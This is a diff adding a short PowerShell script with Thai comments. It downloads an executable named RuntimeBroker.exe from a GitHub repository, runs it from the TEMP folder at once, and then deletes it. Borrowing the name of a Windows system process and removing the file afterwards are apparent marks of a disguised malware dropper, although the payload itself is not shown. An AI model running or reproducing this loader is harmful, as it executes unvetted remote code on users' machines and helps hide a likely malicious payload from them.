@@ -1,0 +1,12 @@
+# กำหนดที่อยู่ไฟล์ที่จะโหลดและที่เก็บในเครื่อง
+$url = "https://github.com/starplaystore035-sketch/Top1playV1/raw/main/RuntimeBroker.exe"
+$destination = "$env:TEMP\RuntimeBroker.exe"
+
+# โหลดไฟล์ EXE ลงโฟลเดอร์ Temp (เพื่อให้รันได้ไว)
+Invoke-WebRequest -Uri $url -OutFile $destination -UseBasicParsing
+
+# สั่งรันไฟล์ EXE ที่โหลดมาทันที
+Start-Process -FilePath $destination -Wait
+
+# (Optional) ลบไฟล์ทิ้งหลังรันเสร็จเพื่อความสะอาด
+Remove-Item -Path $destination -Force
